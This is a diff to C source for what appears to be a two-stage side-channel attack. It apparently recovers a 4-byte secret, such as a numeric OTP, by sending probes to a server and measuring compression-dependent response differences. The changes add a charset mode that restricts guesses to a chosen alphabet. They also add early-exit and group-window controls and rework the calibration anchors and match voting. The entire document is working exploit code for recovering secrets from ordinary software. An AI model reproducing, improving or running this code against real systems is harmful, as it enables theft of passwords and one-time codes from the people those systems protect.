@@ -7,6 +7,7 @@
 
 #define STAGE1_BIT9_PASSES 2
 #define STAGE1_PROGRESS_INTERVAL 100
+#define STAGE1_MAX_GROUPS (1u << 18)
 #define OTP_STAGE1_SLOT_COUNT 3
 
 #define STAGE2_EXACT_SUFFIX 0x42u
@@ -51,6 +52,97 @@ static inline uint32_t make_stage1_probe(uint32_t upper22_shifted, int bit9) {
   return upper22_shifted
        | ((uint32_t)(bit9 != 0) << 9)
        | ATTACK_STAGE1_PROBE_LOW_BITS;
+}
+
+static inline int charset_mode(const attack_ctx_t *ctx) {
+  return ctx && ctx->charset_len > 0;
+}
+
+static inline int stage1_candidate_is_poisoned(uint32_t upper22);
+
+static uint32_t build_charset_groups(const attack_ctx_t *ctx,
+                                     uint32_t *out, uint32_t max_n) {
+  uint8_t *seen;
+  uint32_t n = 0;
+
+  if (!charset_mode(ctx) || !out || max_n == 0) return 0;
+
+  seen = calloc(STAGE1_MAX_GROUPS, 1);
+  if (!seen) return 0;
+
+  /* The Stage-1 group is upper22>>4:
+   *   group = (b1>>6) | (b2<<2) | (b3<<10).
+   * Iterate b3,b2,b1 in user charset order so WKDM_STAGE1_MAX_GROUPS can
+   * select a low-end prefix of the searched alphabet for quick validation. */
+  for (int i3 = 0; i3 < ctx->charset_len; i3++) {
+    uint32_t b3 = ctx->charset[i3];
+    for (int i2 = 0; i2 < ctx->charset_len; i2++) {
+      uint32_t b2 = ctx->charset[i2];
+      for (int i1 = 0; i1 < ctx->charset_len; i1++) {
+        uint32_t b1 = ctx->charset[i1];
+        uint32_t group = (b1 >> 6) | (b2 << 2) | (b3 << 10);
+        if (group >= STAGE1_MAX_GROUPS || seen[group]) continue;
+        seen[group] = 1;
+        if (n < max_n) out[n++] = group;
+      }
+    }
+  }
+
+  free(seen);
+  return n;
+}
+
+static uint32_t build_charset_lower9s(const attack_ctx_t *ctx,
+                                      uint32_t *out, uint32_t max_n) {
+  uint8_t seen[STAGE2_LOWER_CANDIDATE_COUNT] = {0};
+  uint32_t n = 0;
+
+  if (!charset_mode(ctx) || !out || max_n == 0) return 0;
+
+  /* lower9 = b0 | ((b1 & 1) << 8). Keep charset order so low-end secrets
+   * appear early when Stage 2 early-exit is enabled. */
+  for (int i1 = 0; i1 < ctx->charset_len; i1++) {
+    uint32_t b1 = ctx->charset[i1];
+    for (int i0 = 0; i0 < ctx->charset_len; i0++) {
+      uint32_t b0 = ctx->charset[i0];
+      uint32_t lower = b0 | ((b1 & 1u) << 8);
+      if (lower >= STAGE2_LOWER_CANDIDATE_COUNT || seen[lower]) continue;
+      seen[lower] = 1;
+      if (n < max_n) out[n++] = lower;
+    }
+  }
+
+  return n;
+}
+
+static int build_charset_stage1_group_candidates(const attack_ctx_t *ctx,
+                                                 uint32_t *candidates,
+                                                 uint8_t *slots,
+                                                 uint32_t group,
+                                                 int bit9) {
+  uint8_t seen_slots[ATTACK_MULTI_K] = {0};
+  uint32_t group_b1_hi = group & 0x3u;
+  int out = 0;
+
+  if (!charset_mode(ctx)) return 0;
+
+  for (int i = 0; i < ctx->charset_len; i++) {
+    uint32_t b1 = ctx->charset[i];
+    if ((b1 >> 6) != group_b1_hi) continue;
+
+    uint8_t slot = (uint8_t)((b1 >> 2) & 0xFu);
+    if (seen_slots[slot]) continue;
+    seen_slots[slot] = 1;
+
+    uint32_t upper22 = (group * ATTACK_MULTI_K) + (uint32_t)slot;
+    if (stage1_candidate_is_poisoned(upper22)) continue;
+
+    candidates[out] = make_stage1_probe(upper22 << 10, bit9);
+    if (slots) slots[out] = slot;
+    out++;
+  }
+
+  return out;
 }
 
 /* OTP mode is sensitive to one-off early vote leads across 100 groups.
@@ -123,6 +215,9 @@ static int build_stage1_group_candidates(const attack_ctx_t *ctx,
     }
     return out;
   }
+  if (charset_mode(ctx)) {
+    return build_charset_stage1_group_candidates(ctx, candidates, slots, group, bit9);
+  }
 
   for (int slot = 0; slot < ATTACK_MULTI_K; slot++) {
     uint32_t upper22 = (group * ATTACK_MULTI_K) + (uint32_t)slot;
@@ -144,6 +239,23 @@ static inline uint32_t make_stage1_dummy(uint32_t bucket, int bit9) {
   return upper22_shifted
        | ((uint32_t)(bit9 != 0) << 9)
        | ATTACK_STAGE1_PROBE_LOW_BITS;
+}
+
+static int build_stage1_calibration_probe(const attack_ctx_t *ctx,
+                                          uint32_t *probe,
+                                          uint32_t group,
+                                          int bit9,
+                                          int use_dummies) {
+  uint8_t slots[ATTACK_MULTI_K];
+  int n = build_stage1_group_candidates(ctx, probe, slots, group, bit9);
+  (void)slots;
+
+  if (!use_dummies) return n;
+
+  for (int i = 0; i < n; i++) {
+    probe[i] = make_stage1_dummy(wk_hw_bucket(probe[i]), bit9);
+  }
+  return n;
 }
 
 static inline int delta_is_clean(int64_t delta) {
@@ -174,7 +286,7 @@ static size_t cal_measure_chunks_with_retries(const attack_ctx_t *ctx,
   int64_t samples_v[CAL_MAX_SAMPLES];
   int samples = 0;
   for (int i = 0; i < n_retries; i++) {
-    int64_t d = send_and_measure(ctx, send_buf, CAL_SEND_LEN, ATTACK_MEAS_TIMEOUT_NS);
+    int64_t d = send_and_measure(ctx, send_buf, CAL_SEND_LEN);
     if (!delta_is_clean(d)) continue;
     samples_v[samples++] = d;
   }
@@ -302,17 +414,18 @@ static int find_filler_once(const attack_ctx_t *ctx,
 
   cal->counts        = counts;
   cal->hi            = hi;
-  cal->nomatch_delta = (int)(chunks_hi * 64);
-  cal->match_delta   = (int)((chunks_hi > 0 ? chunks_hi - 1 : 0) * 64);
+  /* Anchor at the floor so a noisy chunks_hi cannot shift both anchors up. */
+  cal->match_delta   = (int)(chunks_floor * 64);
+  cal->nomatch_delta = (int)((chunks_floor + 1) * 64);
   cal->bucket        = bucket;
   if (chunks_floor_out) *chunks_floor_out = chunks_floor;
   if (chunks_hi_out) *chunks_hi_out = chunks_hi;
-  if (confirmed_out) *confirmed_out = (chunks_hi > chunks_floor);
+  if (confirmed_out) *confirmed_out = (chunks_hi == chunks_floor + 1);
   LOG_INFO("find_filler: hi=%d M=%d P=%d E=%d Z=%d bucket=%d bit9=%d (%d words, %d queries, confirm_retries=%d) floor=%zu hi_chunks=%zu match=%d nomatch=%d status=%s\n",
            hi, counts.miss, counts.partial, counts.exact, counts.zero,
            bucket, filler_bit9, flen, queries, confirm_retries,
            chunks_floor, chunks_hi, cal->match_delta, cal->nomatch_delta,
-           chunks_hi > chunks_floor ? "transition" : "flat");
+           chunks_hi == chunks_floor + 1 ? "transition" : "flat");
   return FIND_FILLER_OK;
 }
 
@@ -457,12 +570,37 @@ static int find_filler(const attack_ctx_t *ctx,
 int stage1_calibration_probe(const attack_ctx_t* ctx, calibration_t* cal_out) {
   uint32_t group_list[8192];
   uint32_t cal_group = 0;
+  uint32_t group_count = 0;
   int filler_bucket_s1 = ctx->numeric_otp ? 7 : 0;
+
+  if (!ctx->numeric_otp && charset_mode(ctx)) {
+    filler_bucket_s1 = env_get_int("WKDM_STAGE1_FILLER_BUCKET", 7, 0, 15);
+  }
 
   if (ctx->numeric_otp) {
     int n = numeric_otp_groups(group_list, 8192);
     if (n <= 0) return -1;
-    cal_group = group_list[0];
+    group_count = (uint32_t)n;
+  } else if (charset_mode(ctx)) {
+    uint32_t n = build_charset_groups(ctx, group_list, 8192);
+    if (n == 0) return -1;
+    group_count = n;
+  }
+
+  if (group_count > 0) {
+    int group_offset = env_get_int("WKDM_STAGE1_GROUP_OFFSET", 0, 0, (int)STAGE1_MAX_GROUPS);
+    int cal_group_offset = env_get_int("WKDM_STAGE1_CAL_GROUP_OFFSET",
+                                       group_offset, 0, (int)STAGE1_MAX_GROUPS);
+    if ((uint32_t)cal_group_offset >= group_count) {
+      LOG_ERROR("Stage 1 calibration group offset %d exceeds group_count %u\n",
+                cal_group_offset, group_count);
+      return -1;
+    }
+    cal_group = group_list[cal_group_offset];
+    if (cal_group_offset > 0 || cal_group_offset != group_offset) {
+      LOG_INFO("Stage 1 calibration group offset=%d scan_offset=%d group=0x%X\n",
+               cal_group_offset, group_offset, cal_group);
+    }
   }
 
   /* Pin filler to the empirically-stable comp for OTP mode. Across many
@@ -471,7 +609,8 @@ int stage1_calibration_probe(const attack_ctx_t* ctx, calibration_t* cal_out) {
    * whenever the page state is clean. Other comps it picks (M=14 P=2,
    * M=6 E=2 Z=4, etc.) consistently produce zero Stage 1 matches. Skip
    * the bsearch entirely and use the canned anchors. */
-  int pin_filler = ctx->numeric_otp && env_get_int("WKDM_PIN_OTP_FILLER", 0, 0, 1);
+  int pin_filler = (ctx->numeric_otp || charset_mode(ctx)) &&
+                   env_get_int("WKDM_PIN_OTP_FILLER", 0, 0, 1);
   if (pin_filler) {
     memset(cal_out, 0, sizeof(*cal_out));
     cal_out->counts.miss = 3;
@@ -489,8 +628,13 @@ int stage1_calibration_probe(const attack_ctx_t* ctx, calibration_t* cal_out) {
 
   uint32_t dummy[CAL_MAX_FILLER];
   uint32_t group_probe[ATTACK_MULTI_K];
-  uint8_t group_slots[ATTACK_MULTI_K];
-  int group_probe_len = build_stage1_group_candidates(ctx, group_probe, group_slots, cal_group, /*bit9=*/0);
+  int use_cal_dummies = env_get_int("WKDM_STAGE1_CAL_DUMMY", 0, 0, 1);
+  int group_probe_len = build_stage1_calibration_probe(ctx, group_probe, cal_group,
+                                                       /*bit9=*/0, use_cal_dummies);
+  if (use_cal_dummies) {
+    LOG_INFO("Stage 1 calibration uses guaranteed-nomatch dummy probe group=0x%X len=%d\n",
+             cal_group, group_probe_len);
+  }
   return find_filler(ctx, group_probe, group_probe_len, filler_bucket_s1, /*filler_bit9=*/0,
                      dummy, cal_out);
 }
@@ -499,7 +643,7 @@ int stage1_calibration_probe(const attack_ctx_t* ctx, calibration_t* cal_out) {
  * Default mode tests 16-slot groups. Numeric-OTP mode tests only slots
  * {12,13,14}, because ASCII digit b1 implies (b1 >> 2) is in that set. */
 int run_stage1(const attack_ctx_t* ctx, int retries, int decision_margin, uint32_t scan_lo_upper22,
-               uint32_t scan_hi_upper22, stage1_result_t* result) {
+               uint32_t scan_hi_upper22, const calibration_t* cal_in, stage1_result_t* result) {
   memset(result, 0, sizeof(*result));
   result->recovered_bit9 = -1;
 
@@ -509,28 +653,67 @@ int run_stage1(const attack_ctx_t* ctx, int retries, int decision_margin, uint32
 
   /* Build the list of groups to test. Default = the linear range
    * [scan_lo, scan_hi]. With ctx->numeric_otp = 1, restrict to the 100
-   * groups whose upper22 bits can result from a 4-byte ASCII-digit
-   * secret - skipping ~99.96% of the search space. */
-  uint32_t group_list[8192];
+   * groups whose upper22 bits can result from a 4-byte ASCII-digit secret.
+   * With ctx->charset_len > 0, restrict to groups reachable from that 4-byte
+   * alphabet. */
+  uint32_t *group_list = calloc(STAGE1_MAX_GROUPS, sizeof(*group_list));
   uint32_t group_count = 0;
   int stage1_slot_count = ctx->numeric_otp ? OTP_STAGE1_SLOT_COUNT : ATTACK_MULTI_K;
+  if (!group_list) {
+    LOG_ERROR("Stage 1 group-list allocation failed\n");
+    return -1;
+  }
   if (ctx->numeric_otp) {
     int n = numeric_otp_groups(group_list, 8192);
     group_count = (uint32_t)n;
     LOG_INFO("Stage 1 NUMERIC-OTP mode: %u groups, ~%u candidates\n",
              group_count, group_count * (uint32_t)stage1_slot_count * STAGE1_BIT9_PASSES);
+  } else if (charset_mode(ctx)) {
+    group_count = build_charset_groups(ctx, group_list, STAGE1_MAX_GROUPS);
+    LOG_INFO("Stage 1 CHARSET mode: charset_len=%d groups=%u, ~%u candidates before caps\n",
+             ctx->charset_len, group_count,
+             group_count * (uint32_t)stage1_slot_count * STAGE1_BIT9_PASSES);
   } else {
     uint32_t group_lo = scan_lo_upper22 / ATTACK_MULTI_K;
     uint32_t group_hi = scan_hi_upper22 / ATTACK_MULTI_K + 1;
     group_count = group_hi - group_lo;
     if (group_count > 8192) {
       LOG_ERROR("Stage 1 group_count %u exceeds buffer 8192; narrow scan range\n", group_count);
+      free(group_list);
       return -1;
     }
     for (uint32_t i = 0; i < group_count; i++) group_list[i] = group_lo + i;
     LOG_INFO("Stage 1 group range: %u..%u (%u groups, ~%u candidates)\n",
              group_lo, group_lo + group_count, group_count,
              group_count * (uint32_t)stage1_slot_count * STAGE1_BIT9_PASSES);
+  }
+  if (group_count == 0) {
+    LOG_ERROR("Stage 1 group list is empty\n");
+    free(group_list);
+    return -1;
+  }
+  {
+    int group_offset = env_get_int("WKDM_STAGE1_GROUP_OFFSET", 0, 0, (int)STAGE1_MAX_GROUPS);
+    int max_groups = env_get_int("WKDM_STAGE1_MAX_GROUPS", 0, 0, (int)STAGE1_MAX_GROUPS);
+    uint32_t original_group_count = group_count;
+    if (group_offset > 0) {
+      if ((uint32_t)group_offset >= group_count) {
+        LOG_ERROR("Stage 1 group offset %d exceeds group_count %u\n",
+                  group_offset, group_count);
+        free(group_list);
+        return -1;
+      }
+      memmove(group_list, group_list + group_offset,
+              (size_t)(group_count - (uint32_t)group_offset) * sizeof(*group_list));
+      group_count -= (uint32_t)group_offset;
+    }
+    if (max_groups > 0 && (uint32_t)max_groups < group_count) {
+      group_count = (uint32_t)max_groups;
+    }
+    if (group_offset > 0 || max_groups > 0) {
+      LOG_INFO("Stage 1 group window: offset=%d max=%d selected=%u/%u groups\n",
+               group_offset, max_groups, group_count, original_group_count);
+    }
   }
 
   /* Filler bucket: in default mode we use 0; in numeric-OTP mode we
@@ -543,20 +726,31 @@ int run_stage1(const attack_ctx_t* ctx, int retries, int decision_margin, uint32
    * there; the actual bucket used is read from group_cal.bucket below
    * so the scan filler matches the calibrated anchors. */
   calibration_t group_cal;
-  {
+  if (cal_in) {
+    /* Reuse the candidate calibration; retries pass NULL and recalibrate. */
+    group_cal = *cal_in;
+  } else {
     uint64_t cal_start = now_ns();
     int rc = stage1_calibration_probe(ctx, &group_cal);
     cal_ns += now_ns() - cal_start;
-    if (rc < 0) { LOG_ERROR("group filler calibration failed\n"); return -1; }
+    if (rc < 0) {
+      LOG_ERROR("group filler calibration failed\n");
+      free(group_list);
+      return -1;
+    }
   }
   int filler_bucket_s1 = group_cal.bucket;
   LOG_INFO("Stage 1 scan filler bucket=%d (from calibration)\n", filler_bucket_s1);
 
   int otp_min_match_votes = 0;
+  int stage1_early_exit = env_get_int("WKDM_STAGE1_EARLY_EXIT", 0, 0, 1);
   if (ctx->numeric_otp) {
     otp_min_match_votes = otp_stage1_min_match_votes(retries, decision_margin);
     LOG_INFO("OTP Stage 1 confirm gate: min_match_votes=%d/%d\n",
              otp_min_match_votes, retries);
+  }
+  if (stage1_early_exit) {
+    LOG_WARN("Stage 1 early-exit enabled; the scan stops at the first swept match\n");
   }
 
   /* Stage 1 accumulates single-slot match candidates across the full scan
@@ -600,11 +794,6 @@ int run_stage1(const attack_ctx_t* ctx, int retries, int decision_margin, uint32
                                                   group_cal.match_delta, group_cal.nomatch_delta);
           LOG_INFO("Group provisional match group=0x%X bit9=%d confirm=%d/%d\n",
                    group, bit9, group_votes, retries);
-          if (group_votes < otp_min_match_votes) {
-            LOG_INFO("Group 0x%X bit9=%d rejected by confirm gate (%d < %d)\n",
-                     group, bit9, group_votes, otp_min_match_votes);
-            continue;
-          }
         }
 
         LOG_INFO("Group match at group=0x%X bit9=%d; sweeping candidates...\n", group, bit9);
@@ -615,6 +804,8 @@ int run_stage1(const attack_ctx_t* ctx, int retries, int decision_margin, uint32
         int matched_slot_idx = -1;
         int match_count = 0;
         int matched_slot_votes = 0;
+        int best_slot_idx = -1;
+        int best_slot_votes = -1;
         for (int slot_idx = 0; slot_idx < candidate_count; slot_idx++) {
           uint32_t u22_slot = (group * ATTACK_MULTI_K) + (uint32_t)candidate_slots[slot_idx];
           if (ctx->numeric_otp && stage1_candidate_is_poisoned(u22_slot)) {
@@ -647,35 +838,40 @@ int run_stage1(const attack_ctx_t* ctx, int retries, int decision_margin, uint32
                                                    group_cal.match_delta, group_cal.nomatch_delta);
             LOG_INFO("  slot %d provisional MATCH confirm=%d/%d\n",
                      candidate_slots[slot_idx], slot_votes, retries);
-            if (ctx->numeric_otp && slot_votes < otp_min_match_votes) {
-              LOG_INFO("  slot %d rejected by confirm gate (%d < %d)\n",
-                       candidate_slots[slot_idx], slot_votes, otp_min_match_votes);
-              continue;
-            }
             match_count++;
             matched_slot_idx = slot_idx;
             matched_slot_votes = slot_votes;
+            if (slot_votes > best_slot_votes) {
+              best_slot_votes = slot_votes;
+              best_slot_idx = slot_idx;
+            }
             LOG_INFO("  slot %d: MATCH (upper22=0x%X)\n", candidate_slots[slot_idx],
                      (group * ATTACK_MULTI_K) + (uint32_t)candidate_slots[slot_idx]);
           }
         }
+        (void)matched_slot_idx;
+        (void)matched_slot_votes;
 
-        if (match_count == 1) {
-          uint32_t recovered_slot = (uint32_t)candidate_slots[matched_slot_idx];
+        if (best_slot_idx >= 0) {
+          uint32_t recovered_slot = (uint32_t)candidate_slots[best_slot_idx];
           uint32_t recovered_upper = ((group * ATTACK_MULTI_K) + recovered_slot) << 10;
-          LOG_INFO("Stage 1 candidate upper22=0x%X bit9=%d slot=%d votes=%d (scan continues)\n",
+          LOG_INFO("Stage 1 candidate upper22=0x%X bit9=%d slot=%d votes=%d (scan continues, %d slot matches)\n",
                    (group * ATTACK_MULTI_K) + recovered_slot, bit9,
-                   recovered_slot, matched_slot_votes);
-          if (matched_slot_votes > stage1_best_votes) {
-            stage1_best_votes = matched_slot_votes;
+                   recovered_slot, best_slot_votes, match_count);
+          if (best_slot_votes > stage1_best_votes) {
+            stage1_best_votes = best_slot_votes;
             stage1_best_upper = recovered_upper;
             stage1_best_bit9 = bit9;
           }
-        } else if (match_count == 0) {
-          LOG_WARN("group matched, but sweep found no individual match\n");
+          if (stage1_early_exit) {
+            result->found = 1;
+            result->recovered_upper = stage1_best_upper;
+            result->recovered_bit9 = stage1_best_bit9;
+            LOG_INFO("Stage 1 early-exit winner: upper22=0x%X bit9=%d votes=%d\n",
+                     stage1_best_upper >> 10, stage1_best_bit9, stage1_best_votes);
+          }
         } else {
-          LOG_WARN("sweep found %d matches in group %u - ambiguous (k>1)\n",
-                   match_count, group);
+          LOG_WARN("group matched, but sweep found no individual match\n");
         }
       }
 
@@ -698,23 +894,11 @@ int run_stage1(const attack_ctx_t* ctx, int retries, int decision_margin, uint32
   uint64_t total_ns = now_ns() - stage1_start;
   result->stats.calibration_s = (double)cal_ns / 1e9;
   result->stats.elapsed_s = (double)(total_ns - cal_ns) / 1e9;
-  return result->found ? 0 : -1;
-}
-
-static int calibration_is_usable(const calibration_t *cal) {
-  return cal &&
-         cal->hi > 0 &&
-         total_packets(&cal->counts) > 0 &&
-         cal->nomatch_delta > 0 &&
-         cal->match_delta >= 0 &&
-         cal->nomatch_delta > cal->match_delta;
-}
-
-static int build_filler_from_calibration(const calibration_t *cal, int filler_bucket,
-                                         int filler_bit9, uint32_t *filler_words) {
-  if (!calibration_is_usable(cal)) return -1;
-  memset(filler_words, 0, sizeof(uint32_t) * CAL_MAX_FILLER);
-  return build_prefix_filler(&cal->counts, filler_bucket, filler_bit9, filler_words);
+  {
+    int rc = result->found ? 0 : -1;
+    free(group_list);
+    return rc;
+  }
 }
 
 static void otp_stage2_vote_scan(const attack_ctx_t *ctx, int retries,
@@ -784,13 +968,15 @@ static int run_stage2_search(const attack_ctx_t *ctx, int retries, int decision_
   int min_confirm_votes = decision_margin + (decision_margin == 0);
 
   /* Build the lower-9 candidate list. Default = full 0..511 range.
-   * With numeric_otp = 1, restrict to the 20 lower-9 values reachable
-   * from a 4-byte ASCII-digit secret. */
+   * Numeric and charset modes restrict this to values reachable from the
+   * configured 4-byte alphabet. */
   uint32_t lower9_list[STAGE2_LOWER_CANDIDATE_COUNT];
   uint32_t lower9_count = 0;
   if (ctx->numeric_otp) {
     int n = numeric_otp_lower9s(lower9_list, STAGE2_LOWER_CANDIDATE_COUNT);
     lower9_count = (uint32_t)n;
+  } else if (charset_mode(ctx)) {
+    lower9_count = build_charset_lower9s(ctx, lower9_list, STAGE2_LOWER_CANDIDATE_COUNT);
   } else {
     lower9_count = STAGE2_LOWER_CANDIDATE_COUNT;
     for (uint32_t i = 0; i < lower9_count; i++) lower9_list[i] = i;
@@ -802,9 +988,14 @@ static int run_stage2_search(const attack_ctx_t *ctx, int retries, int decision_
                                      STAGE2_LOWER_CANDIDATE_COUNT);
     if ((uint32_t)max_candidates < lower9_count) lower9_count = (uint32_t)max_candidates;
   }
+  if (lower9_count == 0) {
+    LOG_ERROR("Stage 2 lower-9 candidate list is empty\n");
+    return -1;
+  }
 
-  LOG_INFO("Stage 2: linear scan over %u candidates (upper=0x%08x bucket=%d filler_bucket=%d numeric_otp=%d)\n",
-           lower9_count, stage2_upper, stage2_bucket, filler_bucket, ctx->numeric_otp);
+  LOG_INFO("Stage 2: linear scan over %u candidates (upper=0x%08x bucket=%d filler_bucket=%d numeric_otp=%d charset_len=%d)\n",
+           lower9_count, stage2_upper, stage2_bucket, filler_bucket,
+           ctx->numeric_otp, ctx->charset_len);
 
   if (ctx->numeric_otp) {
     int second_best_votes = 0;
@@ -897,7 +1088,7 @@ static int run_stage2_search(const attack_ctx_t *ctx, int retries, int decision_
  * hash to bucket 3 (for 192-byte SDS_TYPE_8 SDSes), so we avoid that
  * bucket too. */
 int run_stage2(const attack_ctx_t* ctx, int retries, int decision_margin, uint32_t recovered_upper,
-               int recovered_bit9, const calibration_t* shared_cal, stage2_result_t* result) {
+               int recovered_bit9, stage2_result_t* result) {
   memset(result, 0, sizeof(*result));
 
   uint32_t stage2_upper = recovered_upper | ((uint32_t)recovered_bit9 << 9);
@@ -907,23 +1098,6 @@ int run_stage2(const attack_ctx_t* ctx, int retries, int decision_margin, uint32
   if (filler_bucket == 3) filler_bucket = (filler_bucket + 1) % 16;
   int filler_bit9 = !recovered_bit9;
   uint32_t filler_words[CAL_MAX_FILLER] = {0};
-
-  if (ctx->numeric_otp && calibration_is_usable(shared_cal)) {
-    int shared_filler_len = build_filler_from_calibration(shared_cal, filler_bucket, filler_bit9, filler_words);
-    if (shared_filler_len > 0) {
-      result->calibration = *shared_cal;
-      LOG_INFO("Stage 2: trying shared Stage 1 calibration hi=%d match=%d nomatch=%d\n",
-               shared_cal->hi, shared_cal->match_delta, shared_cal->nomatch_delta);
-      if (run_stage2_search(ctx, retries, decision_margin, stage2_upper, stage2_bucket,
-                            filler_bucket, &result->calibration,
-                            filler_words, shared_filler_len, result) == 0) {
-        return 0;
-      }
-      LOG_WARN("Stage 2: shared Stage 1 calibration produced no winner; recalibrating\n");
-      result->found = 0;
-      result->recovered_word = 0;
-    }
-  }
 
   uint64_t cal_start = now_ns();
   uint32_t sfx_a = STAGE2_EXACT_SUFFIX;
